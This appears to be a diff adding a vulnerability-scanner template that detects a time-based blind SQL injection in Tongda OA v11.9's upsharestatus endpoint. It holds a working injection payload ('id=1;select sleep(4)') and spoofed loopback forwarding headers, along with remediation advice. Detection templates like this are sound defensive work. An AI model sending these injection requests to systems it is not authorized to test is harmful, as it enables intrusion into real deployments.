@@ -1,0 +1,90 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2517
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /general/appbuilder/web/portal/workbench/upsharestatus
+    Headers: |-
+      x-forwarded-for: 127.0.0.1
+      x-originating-ip: 127.0.0.1
+      x-remote-ip: 127.0.0.1
+      x-remote-addr: 127.0.0.1
+      Content-Type: application/x-www-form-urlencoded
+    PostData: uid=15&status=1&id=1;select 0
+    AdditionalParams: ""
+    Remark: 基线步骤：延时表达式替换为 0，测量响应耗时
+    ExecuteCondition: ""
+  - Method: POST
+    Url: /general/appbuilder/web/portal/workbench/upsharestatus
+    Headers: |-
+      x-forwarded-for: 127.0.0.1
+      x-originating-ip: 127.0.0.1
+      x-remote-ip: 127.0.0.1
+      x-remote-addr: 127.0.0.1
+      Content-Type: application/x-www-form-urlencoded
+    PostData: uid=15&status=1&id=1;select sleep(4)
+    AdditionalParams: ""
+    Remark: 注入步骤：拼接延时载荷（仅延时探测，不取数）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: time
+    ResponseIndex: 1
+    Target: body
+    Condition: gt_baseline
+    Content: ""
+    Logic: ""
+    DeltaMs: 3000
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - php
+Tech:
+  - tongda
+Tags:
+  - sqli
+  - blind-sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 通达OA v11.9 upsharestatus 后台SQL注入漏洞
+    Description: |-
+      通达OA v11.9 及以下版本中由于某些参数过滤不完善导致后台存在SQL注入漏洞
+      基线时间盲注：第 1 步将延时表达式替换为 0 作基线；第 2 步注入 MySQL SLEEP 延时 4 秒；注入趟耗时 ≥ 基线 + 3000ms 即判定。基线同趟实测，只做延时探测不取数。
+      后端不支持该延时函数、接口需鉴权或网络抖动过大时漏报/偶发误判，命中后建议复核。
+    Solution: 使用参数化查询/预编译语句；对输入做类型与格式校验；数据库账号最小权限；升级官方修复版本。
+    AffectedProducts: 通达OA v11.9 upsharestatus 后台SQL注入漏洞
+  en:
+    Name: Tongda OA SQL Injection (Time-based Blind)
+    Description: |-
+      Baseline time-based blind: step 1 replaces the delay expression with 0 as baseline; step 2 injects MySQL SLEEP delay of 4 s; >= baseline + 3000 ms confirms it. Delay probing only.
+      Misses when the backend lacks the delay function or the endpoint requires authentication; verify after a hit.
+    Solution: Use parameterized queries/prepared statements; validate input types; least-privilege DB accounts; upgrade to the official fixed version.
+    AffectedProducts: Tongda OA
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://www.yuque.com/mstir/xinyue-wiki/1af958320726163fcfea822d6355f29f
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
